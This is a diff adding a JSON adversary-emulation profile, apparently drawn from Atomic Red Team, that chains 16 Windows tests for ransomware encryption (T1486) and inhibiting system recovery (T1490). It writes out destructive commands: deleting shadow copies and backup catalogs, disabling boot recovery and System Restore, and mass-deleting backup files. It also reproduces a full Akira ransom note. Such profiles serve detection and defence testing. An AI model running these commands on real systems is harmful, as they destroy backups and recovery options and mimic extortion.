@@ -1,0 +1,159 @@
+{
+  "profile_id": "full_chain_impact",
+  "name": "Complete Impact Sequence",
+  "tactical_phase": "Impact",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Comprehensive validation profile executing all 16 Windows-native tests across 2 techniques for impact.",
+  "technique_ids": [
+    "T1486",
+    "T1490"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5,
+    6,
+    7,
+    8,
+    9,
+    10,
+    11,
+    12,
+    13,
+    14,
+    15,
+    16
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1486",
+      "technique_name": "Data Encrypted for Impact",
+      "name": "PureLocker Ransom Note",
+      "auto_generated_guid": "649349c7-9abf-493b-a7a2-b1aa4d141528",
+      "executor": "command_prompt",
+      "command": "echo T1486 - Purelocker Ransom Note > %USERPROFILE%\\Desktop\\YOUR_FILES.txt\n"
+    },
+    {
+      "technique_id": "T1486",
+      "technique_name": "Data Encrypted for Impact",
+      "name": "Data Encrypted with GPG4Win",
+      "auto_generated_guid": "4541e2c2-33c8-44b1-be79-9161440f1718",
+      "executor": "powershell",
+      "command": "Set-Content -Path \"#{File_to_Encrypt_Location}\" -Value \"populating this file with some text\"  # Create the test.txt file again in case prereqs failed\ncmd /c \"`\"C:\\Program Files (x86)\\GnuPG\\bin\\gpg.exe`\" --passphrase 'SomeParaphraseBlah' --batch --yes -c `\"#{File_to_Encrypt_Location}`\"\"\n"
+    },
+    {
+      "technique_id": "T1486",
+      "technique_name": "Data Encrypted for Impact",
+      "name": "Data Encrypt Using DiskCryptor",
+      "auto_generated_guid": "44b68e11-9da2-4d45-a0d9-893dabd60f30",
+      "executor": "command_prompt",
+      "command": "\"\"%PROGRAMFILES%\\dcrypt\"\\#{dcrypt_exe}\"\n"
+    },
+    {
+      "technique_id": "T1486",
+      "technique_name": "Data Encrypted for Impact",
+      "name": "Akira Ransomware drop Files with .akira Extension and Ransomnote",
+      "auto_generated_guid": "ab3f793f-2dcc-4da5-9c71-34988307263f",
+      "executor": "powershell",
+      "command": "1..100 | ForEach-Object { $out = new-object byte[] 1073741; (new-object Random).NextBytes($out); [IO.File]::WriteAllBytes(\"c:\\test.$_.akira\", $out) }\necho \"Hi friends\" >> $env:Userprofile\\Desktop\\akira_readme.txt\necho \"\" >> $env:Userprofile\\Desktop\\akira_readme.txt\necho \"Whatever who you are and what your title is if you' re reading this it means the internal infrastructure of your company is fully or partially dead, all your backups - virtual, physical - everything that we managed to reach - are completely removed. Moreover, we have taken a great amount of your corporate data prior to encryption  Well, for now let's keep all the tears and resentment to ourselves and try to build a constructive dialogue. We're fully aware of what damage we caused by locking your internal sources. At the moment. you have to know: \" >> $env:Userprofile\\Desktop\\akira_readme.txt\necho \"1. Dealing with us you will save A LOT due to we are not interested in ruining your financially. We will study in depth your finance, bank income statements, your savings, investments etc. and present our reasonable demand to you. If you have an active cyber insurance, let us know and we will guide you how to properly use it. Also, dragging out the negotiation process will lead to failing of a deal\" >> $env:Userprofile\\Desktop\\akira_readme.txt\necho \"2. Paying us you save your TIME, MONEY, EFFORTS and be back on track within 24 hours approximately. Our decryptor works properly on any files or systems, so you will be able to check it by requesting a test decryption service from the beginning of our conversation. [f you decide to recover on your own, keep in mind that you can permanently lose access to some files or accidently corrupt them \u2014 in this case we won't be able to help.  \" >> $env:Userprofile\\Desktop\\akira_readme.txt\necho \"3. The security report or the exclusive first-hand information that you will receive upon reaching an agreement is of a great value, since NO full audit of your network will show you the vulnerabilities that we' ve managed to detect and used in order to get into. identify backup solutions and upload your data.\" >> $env:Userprofile\\Desktop\\akira_readme.txt\necho \"4. As for your data, if we fail to agree, we will try to sell personal information/trade secrets/databases/source codes \u2014 generally speaking, everything that has a value on the darkmarket - to multiple threat actors at ones.\" >> $env:Userprofile\\Desktop\\akira_readme.txt\necho \"Then all of this will be published in our blog -\" >> $env:Userprofile\\Desktop\\akira_readme.txt\necho \"\" >> $env:Userprofile\\Desktop\\akira_readme.txt\necho \"https://akira.onion\" >> $env:Userprofile\\Desktop\\akira_readme.txt\necho \"\" >> $env:Userprofile\\Desktop\\akira_readme.txt\necho \"5. We're more than negotiable and will definitely find the way to settle this quickly and reach an agreement which will satisfy both of us\" >> $env:Userprofile\\Desktop\\akira_readme.txt\necho \"\" >> $env:Userprofile\\Desktop\\akira_readme.txt\necho \"If you' re indeed interested in our assistance and the services we provide you can reach out to us following simple instructions:\" >> $env:Userprofile\\Desktop\\akira_readme.txt\necho \"\" >> $env:Userprofile\\Desktop\\akira_readme.txt\necho \"1. Install TOR Browser to get access to our chat room - https://www.torproject.org/download/.\" >> $env:Userprofile\\Desktop\\akira_readme.txt\necho \"2. Paste this link - https://akira.onion\" >> $env:Userprofile\\Desktop\\akira_readme.txt\necho \"3. Use this code - - to log into our chat.\" >> $env:Userprofile\\Desktop\\akira_readme.txt\necho \"\" >> $env:Userprofile\\Desktop\\akira_readme.txt\necho \"Keep in mind that the faster you will get in touch, the less damage we cause\" >> $env:Userprofile\\Desktop\\akira_readme.txt\n"
+    },
+    {
+      "technique_id": "T1490",
+      "technique_name": "Inhibit System Recovery",
+      "name": "Windows - Delete Volume Shadow Copies",
+      "auto_generated_guid": "43819286-91a9-4369-90ed-d31fb4da2c01",
+      "executor": "command_prompt",
+      "command": "vssadmin.exe delete shadows /all /quiet\n"
+    },
+    {
+      "technique_id": "T1490",
+      "technique_name": "Inhibit System Recovery",
+      "name": "Windows - Delete Volume Shadow Copies via WMI",
+      "auto_generated_guid": "6a3ff8dd-f49c-4272-a658-11c2fe58bd88",
+      "executor": "command_prompt",
+      "command": "wmic.exe shadowcopy delete\n"
+    },
+    {
+      "technique_id": "T1490",
+      "technique_name": "Inhibit System Recovery",
+      "name": "Windows - wbadmin Delete Windows Backup Catalog",
+      "auto_generated_guid": "263ba6cb-ea2b-41c9-9d4e-b652dadd002c",
+      "executor": "command_prompt",
+      "command": "wbadmin delete catalog -quiet\n"
+    },
+    {
+      "technique_id": "T1490",
+      "technique_name": "Inhibit System Recovery",
+      "name": "Windows - Disable Windows Recovery Console Repair",
+      "auto_generated_guid": "cf21060a-80b3-4238-a595-22525de4ab81",
+      "executor": "command_prompt",
+      "command": "bcdedit.exe /set {default} bootstatuspolicy ignoreallfailures\nbcdedit.exe /set {default} recoveryenabled no\n"
+    },
+    {
+      "technique_id": "T1490",
+      "technique_name": "Inhibit System Recovery",
+      "name": "Windows - Delete Volume Shadow Copies via WMI with PowerShell",
+      "auto_generated_guid": "39a295ca-7059-4a88-86f6-09556c1211e7",
+      "executor": "powershell",
+      "command": "Get-WmiObject Win32_Shadowcopy | ForEach-Object {$_.Delete();}\n"
+    },
+    {
+      "technique_id": "T1490",
+      "technique_name": "Inhibit System Recovery",
+      "name": "Windows - Delete Backup Files",
+      "auto_generated_guid": "6b1dbaf6-cc8a-4ea6-891f-6058569653bf",
+      "executor": "command_prompt",
+      "command": "del /s /f /q c:\\*.VHD c:\\*.bac c:\\*.bak c:\\*.wbcat c:\\*.bkf c:\\Backup*.* c:\\backup*.* c:\\*.set c:\\*.win c:\\*.dsk\n"
+    },
+    {
+      "technique_id": "T1490",
+      "technique_name": "Inhibit System Recovery",
+      "name": "Windows - wbadmin Delete systemstatebackup",
+      "auto_generated_guid": "584331dd-75bc-4c02-9e0b-17f5fd81c748",
+      "executor": "command_prompt",
+      "command": "wbadmin delete systemstatebackup -keepVersions:0\n"
+    },
+    {
+      "technique_id": "T1490",
+      "technique_name": "Inhibit System Recovery",
+      "name": "Windows - Disable the SR scheduled task",
+      "auto_generated_guid": "1c68c68d-83a4-4981-974e-8993055fa034",
+      "executor": "command_prompt",
+      "command": "schtasks.exe /Change /TN \"\\Microsoft\\Windows\\SystemRestore\\SR\" /disable\n"
+    },
+    {
+      "technique_id": "T1490",
+      "technique_name": "Inhibit System Recovery",
+      "name": "Disable System Restore Through Registry",
+      "auto_generated_guid": "66e647d1-8741-4e43-b7c1-334760c2047f",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows NT\\SystemRestore\" /v \"DisableConfig\" /t \"REG_DWORD\" /d \"1\" /f\nreg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows NT\\SystemRestore\" /v \"DisableSR\" /t \"REG_DWORD\" /d \"1\" /f\nreg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\SystemRestore\" /v \"DisableConfig\" /t \"REG_DWORD\" /d \"1\" /f\nreg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\SystemRestore\" /v \"DisableSR\" /t \"REG_DWORD\" /d \"1\" /f\n"
+    },
+    {
+      "technique_id": "T1490",
+      "technique_name": "Inhibit System Recovery",
+      "name": "Windows - vssadmin Resize Shadowstorage Volume",
+      "auto_generated_guid": "da558b07-69ae-41b9-b9d4-4d98154a7049",
+      "executor": "powershell",
+      "command": "vssadmin resize shadowstorage /For=C: /On=C: /MaxSize=20%"
+    },
+    {
+      "technique_id": "T1490",
+      "technique_name": "Inhibit System Recovery",
+      "name": "Modify VSS Service Permissions",
+      "auto_generated_guid": "a4420f93-5386-4290-b780-f4f66abc7070",
+      "executor": "command_prompt",
+      "command": "sc sdset VSS D:(D;;GA;;;NU)(D;;GA;;;WD)(D;;GA;;;AN)S:(AU;FA;GA;;;WD)(AU;OIIOFA;GA;;;WD)\n"
+    },
+    {
+      "technique_id": "T1490",
+      "technique_name": "Inhibit System Recovery",
+      "name": "Windows - Delete Volume Shadow Copies via Diskshadow",
+      "auto_generated_guid": "42111a6f-7e7f-482c-9b1b-3cfd090b999c",
+      "executor": "powershell",
+      "command": "\"delete shadows all\" | diskshadow.exe\n"
+    }
+  ]
+}
